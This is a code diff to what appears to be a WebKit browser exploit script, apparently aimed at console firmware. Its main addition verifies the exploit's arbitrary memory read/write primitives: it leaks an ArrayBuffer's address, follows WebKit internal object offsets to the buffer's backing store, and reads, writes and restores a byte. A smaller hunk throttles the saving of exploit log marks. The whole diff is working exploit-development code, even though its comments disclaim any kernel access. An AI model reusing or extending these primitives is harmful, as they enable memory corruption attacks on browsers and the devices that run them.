@@ -260,9 +260,15 @@ function mark(tag, detail) {
   // Persist genuine runtime marks for inspection after a successful return.
   // Never claim that a missing log means success: a crashed WebProcess may
   // never flush its last entries.
+  // Avoid repeated synchronous localStorage writes during the hot probe.
+  // A crash can still lose the last unflushed marks.
   try {
-    localStorage.setItem("bd1404.online.lastlog", lines.join("\n"));
-    localStorage.setItem("bd1404.online.lasttime", new Date().toISOString());
+    const now = Date.now();
+    if (!mark.lastPersist || now - mark.lastPersist >= 1500 || /(?:ERROR|FAIL|AG-PROBE-RETURN|AG-HANDOFF|AG-PROBE-START|FW1404-PROBE-ROUTE)/.test(tag)) {
+      localStorage.setItem("bd1404.online.lastlog", lines.join("\n"));
+      localStorage.setItem("bd1404.online.lasttime", new Date().toISOString());
+      mark.lastPersist = now;
+    }
   } catch (storageError) {}
 
   if (SHOW_LOG && outEl) {
@@ -486,9 +492,55 @@ let allDone = false,
       mark(
         "PRIMITIVE-ONLY",
         primitiveOk
-          ? "BASE-ALIGN-ONLY (arbitrary read/write NOT verified)"
+          ? "BASE-ALIGN-ONLY (independent verifier follows)"
           : "FAIL (module base alignment)",
       );
+      // Independent, reversible verification on a fresh userland-owned buffer.
+      // No kernel address, syscall, ROP, or firmware patch is involved.
+      // This verifies the actual installed p.read1/p.write1 primitives, not
+      // merely that a function exists or a module base is aligned.
+      let rwVerified = false;
+      try {
+        const owned = new ArrayBuffer(64);
+        const bytes = new Uint8Array(owned);
+        for (let i = 0; i < bytes.length; i++) bytes[i] = (i * 37 + 19) & 255;
+        const obj = pp.leakval(owned);
+        const impl = pp.read8(obj.add32(off.wk_ArrayBuffer_m_impl));
+        const backing = pp.read8(impl.add32(off.wk_ArrayBuffer_m_contents_m_data));
+        const target = backing.add32(23);
+        const original = bytes[23];
+        const readBefore = pp.read1(target);
+        if (readBefore !== original) throw new Error("read mismatch: JS=" + original + " p=" + readBefore);
+        mark("WEBKIT-READ-VERIFIED", "owned ArrayBuffer byte matched independently; kernel R/W NOT implied");
+        const changed = original ^ 0x5a;
+        let attemptedWrite = false;
+        try {
+          attemptedWrite = true;
+          pp.write1(target, changed);
+          const jsObserved = bytes[23];
+          const pObserved = pp.read1(target);
+          if (jsObserved !== changed || pObserved !== changed) {
+            throw new Error("write mismatch: JS=" + jsObserved + " p=" + pObserved);
+          }
+          rwVerified = true;
+          mark("WEBKIT-RW-VERIFIED", "reversible byte write observed by independent JS view and p.read1; userland only");
+        } finally {
+          // Always restore the original byte even if verification fails.
+          if (attemptedWrite) {
+            try { pp.write1(target, original); } catch (restoreErr) {
+              mark("WEBKIT-RESTORE-ERROR", String(restoreErr));
+            }
+          }
+          if (bytes[23] !== original) {
+            bytes[23] = original;
+            mark("WEBKIT-RESTORE-FALLBACK", "restored via JS-owned view");
+          }
+        }
+        if (bytes[23] !== original) throw new Error("buffer restore verification failed");
+      } catch (verifyError) {
+        mark("WEBKIT-RW-UNVERIFIED", String(verifyError));
+      }
+      mark("WEBKIT-RW-RESULT", rwVerified ? "USERLAND_RW_VERIFIED" : "UNVERIFIED");
 
       allDone = true;
       finishUI(false); // Do not display success for alignment-only evidence.
